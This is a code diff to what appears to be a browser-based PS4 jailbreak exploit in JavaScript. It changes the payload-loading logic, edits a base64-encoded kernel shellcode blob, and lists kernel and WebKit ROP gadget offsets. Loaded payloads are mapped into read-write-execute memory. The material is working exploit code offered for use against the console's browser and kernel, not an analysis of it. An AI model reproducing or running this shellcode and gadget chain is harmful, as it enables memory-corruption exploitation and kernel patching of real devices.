@@ -154,22 +154,73 @@ async function post_jailbreak() {
   await load_bin();
 }
 
+/* ✅ ينتظر المستخدم يختار payload من الواجهة */
+function waitForPayloadSelection(timeoutMs = 5 * 60 * 1000) {
+  return new Promise((resolve) => {
+    let current = null;
+    if (typeof window.getSelectedPayloadFile === "function") {
+      current = window.getSelectedPayloadFile();
+    } else if (typeof localStorage !== "undefined") {
+      current = localStorage.getItem("ps4_payload_file")
+             || localStorage.getItem("ps4_payload_choice");
+    }
+
+    if (current) {
+      resolve(current);
+      return;
+    }
+
+    let done = false;
+    const finish = (file) => {
+      if (done) return;
+      done = true;
+      window.removeEventListener("payload-choice-changed", onChoice);
+      clearTimeout(timer);
+      resolve(file);
+    };
+    const onChoice = (ev) => {
+      const d = (ev && ev.detail) || {};
+      let file = d.file || null;
+      if (!file && d.choice) file = d.choice;
+      if (file && !file.endsWith(".bin") && !file.endsWith(".elf")) {
+        file += ".bin";
+      }
+      finish(file);
+    };
+
+    window.addEventListener("payload-choice-changed", onChoice);
+
+    const timer = setTimeout(() => {
+      finish(null);
+    }, timeoutMs);
+  });
+}
+
 async function load_bin() {
-let selectedFile = 'payload.bin';
-if (typeof window.getSelectedPayloadFile === 'function') {
-  selectedFile = window.getSelectedPayloadFile();
-} else if (typeof localStorage !== 'undefined' && localStorage.getItem("ps4_payload_choice")) {
-  selectedFile = localStorage.getItem("ps4_payload_choice");
-}
+  let selectedFile = null;
+  if (typeof window.getSelectedPayloadFile === "function") {
+    selectedFile = window.getSelectedPayloadFile();
+  } else if (typeof localStorage !== "undefined") {
+    selectedFile = localStorage.getItem("ps4_payload_file")
+                || localStorage.getItem("ps4_payload_choice");
+  }
+  if (!selectedFile) {
+    logger.warn("Waiting for user to select a payload...");
+    selectedFile = await waitForPayloadSelection();
+  }
+  if (!selectedFile) {
+    logger.warn("No payload selected (timeout). Skipping load_bin().");
+    return;
+  }
 
-if (!selectedFile.endsWith('.bin') && !selectedFile.endsWith('.elf')) {
-  selectedFile += '.bin';
-}
+  if (!selectedFile.endsWith('.bin') && !selectedFile.endsWith('.elf')) {
+    selectedFile += '.bin';
+  }
 
-const payloadPath = `src/ps4/${selectedFile}`;
-logger.info(`Loading payload binary: ${payloadPath}`);
+  const payloadPath = `src/ps4/${selectedFile}`;
+  logger.info(`Loading payload binary: ${payloadPath}`);
 
-const bin_u8 = await load_file(payloadPath);
+  const bin_u8 = await load_file(payloadPath);
 
   const size = bin_u8.length.alignUp(PAGE_SIZE);
   const prot = PROT_READ | PROT_WRITE | PROT_EXEC;
@@ -216,7 +267,7 @@ const impl_map = {
       k_jmp_qword_ptr_rsi: 0x4c7ad,
 
       k_shellcode:
-        'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wAAAL7rAAAAv+sAAABBuOsAAABBuesEAABBupDp//9IgcLtxQQAZomBdGhiAMaBzQoAAOvGgf0TJwDrxoFBFCcA68aBvRQnAOvGgQEVJwDrxoGtFicA68aBXRsnAOvGgS0cJwDrZomxX3FiAMeBkAQAAAAAAADGgcIEAADrZom5uQQAAGZEiYG1BAAAxoEGGgAA62ZEiYmLCwgAZkSJkcSuIwDGgX+2IwDrx4FAGyIASDHAw8aBKmMWADfGgS1jFgA3x4EgBRABAgAAAEiJkSgFEAHHgUwFEAEBAAAADyDASA0AAAEADyLADyDASCX///7/DyLAuOsGAABBu+tIAAAx0jH2ZomBQ1pBAL8BAAAASLhBg7+gBAAAAEG4AQAAAEiJgUtaQQC4BAAAAEG5SYv//2aJgV1aQQC4BAAAAGaJgWpaQQC4BQAAAGaJgYJaQQC4BQAAAGZEiZkBWkEAx4FZWkEASYuH0MaBX1pBAADHgWZaQQBJi7ewxoFsWkEAAMeBflpBAEmLh0DGgYRaQQAAx4GLWkEASYu3IGaJgY9aQQDGgZFaQQAAx4GjWkEASY2/wGaJkadaQQDGgalaQQAAx4GvWkEASY2/4GaJsbNaQQDGgbVaQQAAx4HCWkEASY2/AGaJucZaQQDGgchaQQAAx4HOWkEASY2/IGZEiYHSWkEAxoHUWkEAAGZEiYnfWkEAxoHhWkEA/w8gwEgNAAABAA8iwDHAww==',
+        'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wAAAL7rAAAAv+sAAABBuOsAAABBuesEAABBupDp//9IgcLtxQQAZomBdGhiAMaBzQoAAOvGgf0TJwDrxoFBFCcA68aBvRQnAOvGgQEVJwDrxoGtFicA68aBXRsnAOvGgS0cJwDrZomxX3FiAMeBkAQAAAAAAADGgcIEAADrZom5uQQAAGZEiYG1BAAAxoEGGgAA62ZEiYmLCwgAZkSJkcSuIwDGgX+2IwDrx4FAGyIASDHAw8aB2mIWADfGgd1iFgA3x4EgBRABAgAAAEiJkSgFEAHHgUwFEAEBAAAADyDASA0AAAEADyLADyDASCX///7/DyLAuOsGAABBu+tIAAAx0jH2ZomBQ1pBAL8BAAAASLhBg7+gBAAAAEG4AQAAAEiJgUtaQQC4BAAAAEG5SYv//2aJgV1aQQC4BAAAAGaJgWpaQQC4BQAAAGaJgYJaQQC4BQAAAGZEiZkBWkEAx4FZWkEASYuH0MaBX1pBAADHgWZaQQBJi7ewxoFsWkEAAMeBflpBAEmLh0DGgYRaQQAAx4GLWkEASYu3IGaJgY9aQQDGgZFaQQAAx4GjWkEASY2/wGaJkadaQQDGgalaQQAAx4GvWkEASY2/4GaJsbNaQQDGgbVaQQAAx4HCWkEASY2/AGaJucZaQQDGgchaQQAAx4HOWkEASY2/IGZEiYHSWkEAxoHUWkEAAGZEiYnfWkEAxoHhWkEA/w8gwEgNAAABAA8iwDHAww==',
 
       lk__error: 0xcb80,
       lc_strerror: 0x394f0,
@@ -737,7 +788,7 @@ const impl_map = {
       },
       get wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX() {
         return webkit_base.add(0x25d6998);
-      }
+      },
     },
     0x50: {
       k_kl_lock: 0xe6c20,
